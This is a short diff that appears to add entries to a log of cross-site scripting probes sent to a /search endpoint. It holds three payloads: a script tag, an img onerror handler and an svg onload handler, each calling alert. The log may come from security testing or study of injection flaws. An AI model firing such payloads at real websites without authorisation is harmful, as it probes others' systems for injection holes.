@@ -1,0 +1,3 @@
+[2025-12-28 16:58:10.813018] /search | Payload: <script>alert('XSS1')</script>
+[2025-12-28 16:58:10.821030] /search | Payload: <img src=x onerror=alert('XSS2')>
+[2025-12-28 16:58:10.829614] /search | Payload: <svg onload=alert('XSS3')>
